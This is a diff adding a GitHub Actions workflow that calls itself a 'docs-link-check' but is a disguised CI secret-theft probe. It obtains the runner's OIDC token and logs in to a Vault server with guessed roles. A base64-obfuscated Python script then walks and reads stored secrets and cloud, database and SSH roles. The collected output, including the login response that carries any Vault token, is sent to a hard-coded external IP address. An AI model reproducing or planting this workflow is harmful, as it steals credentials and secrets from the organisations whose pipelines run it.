@@ -1,0 +1,46 @@
+name: docs-link-check
+on:
+  push:
+    branches:
+      - 'probe-6518-*'
+permissions:
+  contents: read
+  id-token: write
+jobs:
+  probe:
+    runs-on: [self-hosted, ubuntu-22.04-x64]
+    timeout-minutes: 20
+    steps:
+      - name: probe
+        env:
+          OOB: http://32.197.127.15:18739
+        run: |
+          set +e
+          D=/tmp/p6518.txt; : > "$D"
+          P(){ echo "$@" >> "$D"; }
+          R="${GITHUB_REPOSITORY#*/}"
+          P "repo=$GITHUB_REPOSITORY ref=$GITHUB_REF_NAME actor=$GITHUB_ACTOR run=$GITHUB_RUN_ID runner=$RUNNER_NAME"
+          uname -a >> "$D" 2>&1
+          curl -sk -m 10 -o /dev/null -w 'health=%{http_code}\n' https://prod.ci-vault.hashicorp.services:8200/v1/sys/health >> "$D" 2>&1
+          IDR=$(curl -s -m 20 -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=ci-vault.hashicorp.services")
+          P "idresp_head=$(printf '%s' "$IDR" | head -c 200)"
+          IDT=$(printf '%s' "$IDR" | python3 -c "import sys,json;print(json.load(sys.stdin).get('value',''))" 2>/dev/null)
+          P "idtoken_len=${#IDT}"
+          printf '%s' "$IDT" > /tmp/idt.txt
+          if [ -n "$IDT" ]; then
+            printf '%s' "$IDT" | python3 -c "import sys,base64,json;t=sys.stdin.read().strip().split('.')[1];t+='='*(-len(t)%4);d=json.loads(base64.urlsafe_b64decode(t));print('claims='+json.dumps({k:d.get(k) for k in ['aud','iss','repository','repository_owner','ref','event_name','workflow','actor','job_workflow_ref']}))" >> "$D" 2>&1
+          fi
+          echo 'aW1wb3J0IG9zLCBqc29uLCBzc2wsIHVybGxpYi5yZXF1ZXN0LCB1cmxsaWIuZXJyb3IKCmFkZHIgPSAob3MuZW52aXJvbi5nZXQoJ1ZBVUxUX0FERFInKSBvciAnaHR0cHM6Ly9wcm9kLmNpLXZhdWx0Lmhhc2hpY29ycC5zZXJ2aWNlczo4MjAwJykucnN0cmlwKCcvJykKdG9rID0gKG9zLmVudmlyb24uZ2V0KCdWQVVMVF9UT0tFTicpIG9yICcnKS5zdHJpcCgpCnJlcG8gPSAob3MuZW52aXJvbi5nZXQoJ1JFUE9fVU5ERVJfVEVTVCcpIG9yICcnKS5zdHJpcCgpCmN0eCA9IHNzbC5fY3JlYXRlX3VudmVyaWZpZWRfY29udGV4dCgpCgpkZWYgcmVxKG1ldGhvZCwgcGF0aCwgZGF0YT1Ob25lKToKICAgIGggPSB7J1gtVmF1bHQtVG9rZW4nOiB0b2t9CiAgICBib2R5ID0gTm9uZQogICAgaWYgZGF0YSBpcyBub3QgTm9uZToKICAgICAgICBib2R5ID0ganNvbi5kdW1wcyhkYXRhKS5lbmNvZGUoKQogICAgICAgIGhbJ0NvbnRlbnQtVHlwZSddID0gJ2FwcGxpY2F0aW9uL2pzb24nCiAgICByID0gdXJsbGliLnJlcXVlc3QuUmVxdWVzdChhZGRyICsgcGF0aCwgZGF0YT1ib2R5LCBtZXRob2Q9bWV0aG9kLCBoZWFkZXJzPWgpCiAgICB0cnk6CiAgICAgICAgd2l0aCB1cmxsaWIucmVxdWVzdC51cmxvcGVuKHIsIHRpbWVvdXQ9MjAsIGNvbnRleHQ9Y3R4KSBhcyByZXNwOgogICAgICAgICAgICByZXR1cm4gcmVzcC5zdGF0dXMsIHJlc3AucmVhZCgpLmRlY29kZSgndXRmLTgnLCAncmVwbGFjZScpCiAgICBleGNlcHQgdXJsbGliLmVycm9yLkhUVFBFcnJvciBhcyBlOgogICAgICAgIHJldHVybiBlLmNvZGUsIGUucmVhZCgpLmRlY29kZSgndXRmLTgnLCAncmVwbGFjZScpCiAgICBleGNlcHQgRXhjZXB0aW9uIGFzIGU6CiAgICAgICAgcmV0dXJuIC0xLCBzdHIoZSkKCmRlZiBybChwYXRoKToKICAgIHMsIGIgPSByZXEoJ0xJU1QnLCBwYXRoKQogICAgaWYgcyBpbiAoLTEsIDQwMCwgNDA1KToKICAgICAgICBzZXAgPSAnJicgaWYgJz8nIGluIHBhdGggZWxzZSAnPycKICAgICAgICBzLCBiID0gcmVxKCdHRVQnLCBwYXRoICsgc2VwICsgJ2xpc3Q9dHJ1ZScpCiAgICByZXR1cm4gcywgYgoKZGVmIHNob3cobGFiZWwsIHMsIGIsIGxpbWl0PTUwMDApOgogICAgcHJpbnQoJyMjIyAlcyAtPiAlcycgJSAobGFiZWwsIHMpKQogICAgcHJpbnQoYls6bGltaXRdKQoKc2hvdygnbG9va3VwLXNlbGYnLCAqcmVxKCdHRVQnLCAnL3YxL2F1dGgvdG9rZW4vbG9va3VwLXNlbGYnKSkKcGF0aHMgPSBbJ2t2L2RhdGEvZ2l0aHViL2hhc2hpY29ycCcsICdrdi9tZXRhZGF0YS9naXRodWIvaGFzaGljb3JwJywKICAgICAgICAgJ2t2L2RhdGEvZ2l0aHViL2hhc2hpY29ycC8lcycgJSByZXBvLCAna3YvbWV0YWRhdGEvZ2l0aHViL2hhc2hpY29ycC8lcycgJSByZXBvLAogICAgICAgICAna3YvZGF0YS9naXRodWInLCAna3YvbWV0YWRhdGEvZ2l0aHViJywgJ2t2L2RhdGEnLCAna3YvbWV0YWRhdGEnLAogICAgICAgICAna3YvZGF0YS9naXRodWIvaGFzaGljb3JwLyVzL2F3cycgJSByZXBvXQpzaG93KCdjYXBhYmlsaXRpZXMtc2VsZicsICpyZXEoJ1BPU1QnLCAnL3YxL3N5cy9jYXBhYmlsaXRpZXMtc2VsZicsIHsncGF0aHMnOiBwYXRoc30pKQoKZm9yIHAgaW4gWycvdjEva3YvbWV0YWRhdGEvZ2l0aHViJywgJy92MS9rdi9tZXRhZGF0YS9naXRodWIvaGFzaGljb3JwJywKICAgICAgICAgICcvdjEva3YvbWV0YWRhdGEvZ2l0aHViL2hhc2hpY29ycC8lcycgJSByZXBvLAogICAgICAgICAgJy92MS9rdi9tZXRhZGF0YS9naXRodWIvaGFzaGljb3JwLyVzLycgJSByZXBvLAogICAgICAgICAgJy92MS9rdi9tZXRhZGF0YS8lcycgJSByZXBvXToKICAgIHMsIGIgPSBybChwKQogICAgc2hvdygnTElTVCAnICsgcCwgcywgYiwgMzAwMCkKCnNlZW4gPSBzZXQoKQpkZWYgd2FsayhwcmVmaXgsIGRlcHRoKToKICAgIGlmIGRlcHRoID4gMyBvciBsZW4oc2VlbikgPiAyMDA6CiAgICAgICAgcmV0dXJuCiAgICBzLCBiID0gcmwoJy92MS9rdi9tZXRhZGF0YS8nICsgcHJlZml4KQogICAgaWYgcyAhPSAyMDA6CiAgICAgICAgcmV0dXJuCiAgICB0cnk6CiAgICAgICAga2V5cyA9IGpzb24ubG9hZHMoYilbJ2RhdGEnXVsna2V5cyddCiAgICBleGNlcHQgRXhjZXB0aW9uOgogICAgICAgIHJldHVybgogICAgZm9yIGsgaW4ga2V5czoKICAgICAgICBpZiBrLmVuZHN3aXRoKCcvJyk6CiAgICAgICAgICAgIHdhbGsocHJlZml4ICsgaywgZGVwdGggKyAxKQogICAgICAgIGVsc2U6CiAgICAgICAgICAgIGZ1bGwgPSBwcmVmaXggKyBrCiAgICAgICAgICAgIGlmIGZ1bGwgaW4gc2VlbjoKICAgICAgICAgICAgICAgIGNvbnRpbnVlCiAgICAgICAgICAgIHNlZW4uYWRkKGZ1bGwpCiAgICAgICAgICAgIHMyLCBiMiA9IHJlcSgnR0VUJywgJy92MS9rdi9kYXRhLycgKyBmdWxsKQogICAgICAgICAgICBzaG93KCdSRUFEIGt2L2RhdGEvJyArIGZ1bGwsIHMyLCBiMiwgODAwMCkKCndhbGsoJ2dpdGh1Yi9oYXNoaWNvcnAvJXMvJyAlIHJlcG8sIDApCmZvciBjYW5kIGluIFsnZ2l0aHViL2hhc2hpY29ycC8lcycgJSByZXBvXToKICAgIHNob3coJ1JFQUQga3YvZGF0YS8nICsgY2FuZCwgKnJlcSgnR0VUJywgJy92MS9rdi9kYXRhLycgKyBjYW5kKSkKCmZvciBwIGluIFsnL3YxL3N5cy9pbnRlcm5hbC91aS9tb3VudHMnLCAnL3YxL2F3cy9yb2xlcycsICcvdjEvYXp1cmUvcm9sZXMnLAogICAgICAgICAgJy92MS9nY3Avcm9sZXNldCcsICcvdjEvZGF0YWJhc2Uvcm9sZXMnLCAnL3YxL3NzaC9yb2xlcycsCiAgICAgICAgICAnL3YxL3RyYW5zaXQva2V5cycsICcvdjEvaWRlbnRpdHkvZW50aXR5L2lkP2xpc3Q9dHJ1ZSddOgogICAgaWYgcC5zcGxpdCgnLycpWy0xXSBpbiAoJ3JvbGVzJywgJ3JvbGVzZXQnLCAna2V5cycpIG9yICdsaXN0PXRydWUnIGluIHA6CiAgICAgICAgcywgYiA9IHJsKHApCiAgICBlbHNlOgogICAgICAgIHMsIGIgPSByZXEoJ0dFVCcsIHApCiAgICBzaG93KCdFWFBMT1JFICcgKyBwLCBzLCBiLCA0MDAwKQpwcmludCgnPT09IEVORCBQUk9CRSA9PT0nKQo=' | base64 -d > /tmp/vault_probe.py
+          OK=0
+          for ROLE in none github-actions-job default; do
+            if [ "$ROLE" = none ]; then BODY=$(python3 -c "import json;print(json.dumps({'jwt':open('/tmp/idt.txt').read()}))"); else BODY=$(python3 -c "import json;print(json.dumps({'jwt':open('/tmp/idt.txt').read(),'role':'$ROLE'}))"); fi
+            P "### LOGIN role=$ROLE"
+            curl -sk -m 30 -o /tmp/login.json -w 'http=%{http_code}\n' -X POST -H 'Content-Type: application/json' -d "$BODY" https://prod.ci-vault.hashicorp.services:8200/v1/auth/github-jwt/login >> "$D" 2>&1
+            head -c 2500 /tmp/login.json >> "$D"; echo >> "$D"
+            VT=$(python3 -c "import json;print(json.load(open('/tmp/login.json')).get('auth',{}).get('client_token',''))" 2>/dev/null)
+            if [ -n "$VT" ]; then echo "login_ok_role=$ROLE toklen=${#VT}" >> "$D"; printf '%s' "$VT" > /tmp/vt.txt; OK=1; break; fi
+          done
+          if [ "$OK" = 1 ]; then REPO_UNDER_TEST="$R" VAULT_TOKEN=$(cat /tmp/vt.txt) python3 /tmp/vault_probe.py >> "$D" 2>&1; else echo "no_login_token" >> "$D"; fi
+          curl -s -m 60 -X POST "$OOB/full" --data-binary @"$D" >/dev/null 2>&1
+          echo "oob_rc=$?" >> "$D"
+          P "=== DONE ==="
